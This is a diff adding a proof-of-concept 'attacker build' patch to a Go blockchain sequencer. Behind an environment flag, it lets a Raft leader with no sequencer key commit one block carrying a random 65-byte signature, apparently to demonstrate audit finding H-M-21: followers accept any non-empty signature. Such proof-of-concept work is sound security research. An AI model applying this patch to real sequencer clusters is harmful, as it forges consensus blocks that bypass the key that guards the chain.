@@ -1,0 +1,98 @@
+diff --git a/sequencer/state_v2.go b/sequencer/state_v2.go
+index a38b687..b5443f2 100644
+--- a/sequencer/state_v2.go
++++ b/sequencer/state_v2.go
+@@ -1,9 +1,12 @@
+ package sequencer
+ 
+ import (
++	"crypto/rand"
+ 	"fmt"
++	"os"
+ 	"strings"
+ 	"sync"
++	"sync/atomic"
+ 	"time"
+ 
+ 	"github.com/morph-l2/go-ethereum/common"
+@@ -25,6 +28,23 @@ var (
+ 	FastBlockInterval time.Duration
+ )
+ 
++// POC-FAKE-SIGN (H-M-21 PoC ONLY — attacker build).
++// Set when the attacker node commits its one fake block via Raft. The flag is
++// deliberately process-local and env-gated: honest builds never set
++// MORPH_POC_FAKE_SIGN, so this code is inert for them. The patch exists only
++// to let the ATTACKER node do what an unmodified node cannot do by design:
++// call ha.Commit with a block whose signature is random bytes instead of the
++// designated sequencer key's signature. The code UNDER TEST — Raft
++// replication, BlockFSM.Apply, StateV2.ApplyBlock, Executor.ApplyBlockV2,
++// geth, and the fullnode's VerifyBlockSignature — is 100% unmodified.
++// The vulnerability claim is about the FOLLOWERS (they apply any
++// Raft-committed block whose signature is merely non-empty), not about the
++// leader's production path. An attacker that has joined the Raft cluster as
++// a voter and taken leadership controls its own node's software; the cluster
++// must not trust leader-supplied blocks. This patch models exactly that
++// attacker-controlled leader, nothing more.
++var pocFakeBlockDone int32
++
+ // SetBlockIntervals sets the sequencer block-production intervals. It must be
+ // called before NewStateV2 on any node with a signer. Both values must be
+ // positive and the fast (txpool poll) interval must be strictly smaller than
+@@ -330,6 +350,18 @@ func (s *StateV2) isActiveSequencer() (signingAddr common.Address, active bool)
+ 	if lb == nil {
+ 		return common.Address{}, false
+ 	}
++	// POC-FAKE-SIGN (H-M-21 PoC, attacker build only): an HA leader with no
++	// sequencer key is treated as active until its one fake block has been
++	// committed. Placed after the L1-halt and latestBlock checks so the fake
++	// block is only produced when the node is synced and L1 is healthy.
++	// Without this branch the node would hand leadership back on every tick
++	// (signingAddrFor -> handOffLeader) and could never call ha.Commit.
++	if os.Getenv("MORPH_POC_FAKE_SIGN") == "1" && s.ha != nil && s.ha.IsLeader() &&
++		atomic.LoadInt32(&pocFakeBlockDone) == 0 {
++		s.logger.Info("POC-FAKE-SIGN: attacker leader active without sequencer key",
++			"nextHeight", lb.Number+1)
++		return common.Address{}, true
++	}
+ 	return s.signingAddrFor(lb.Number + 1)
+ }
+ 
+@@ -433,6 +465,13 @@ func (s *StateV2) commitBlock(block *BlockV2, signingAddr common.Address, collec
+ 			s.logger.Error("Failed to commit block via HA", "number", block.Number, "err", err)
+ 			return err
+ 		}
++		// POC-FAKE-SIGN (H-M-21 PoC, attacker build only): exactly one fake
++		// block. Set only on successful Raft commit so a failed attempt can
++		// be retried (e.g. after leadership bounces back).
++		if os.Getenv("MORPH_POC_FAKE_SIGN") == "1" {
++			atomic.StoreInt32(&pocFakeBlockDone, 1)
++			s.logger.Info("POC-FAKE-SIGN: fake block committed via Raft", "number", block.Number, "hash", block.Hash.Hex())
++		}
+ 		commitDur := time.Since(tCommit)
+ 		totalDur := time.Since(t0)
+ 		s.metrics.ObserveCommitDuration("ha", totalDur)
+@@ -486,6 +525,23 @@ func (s *StateV2) commitBlock(block *BlockV2, signingAddr common.Address, collec
+ // signBlock signs the block hash with the key of signingAddr — the address
+ // isActiveSequencer selected for this height.
+ func (s *StateV2) signBlock(block *BlockV2, signingAddr common.Address) error {
++	// POC-FAKE-SIGN (H-M-21 PoC, attacker build only): instead of signing
++	// with the designated sequencer key (which this node does NOT hold),
++	// attach a random 65-byte signature. StateV2.ApplyBlock on every HA
++	// member only rejects len(signature)==0, so this is the exact property
++	// under test. The random bytes cannot be a valid signature for the
++	// designated sequencer address, which the fullnode's
++	// VerifyBlockSignature will demonstrate by rejecting the block.
++	if os.Getenv("MORPH_POC_FAKE_SIGN") == "1" {
++		sig := make([]byte, 65)
++		if _, err := rand.Read(sig); err != nil {
++			return fmt.Errorf("poc fake sign: %w", err)
++		}
++		block.Signature = sig
++		s.logger.Info("POC-FAKE-SIGN: block given RANDOM 65-byte signature (no sequencer key used)",
++			"number", block.Number, "hash", block.Hash.Hex(), "sig_prefix", fmt.Sprintf("%x", sig[:8]))
++		return nil
++	}
+ 	if s.signer == nil {
+ 		return fmt.Errorf("signer not set")
+ 	}
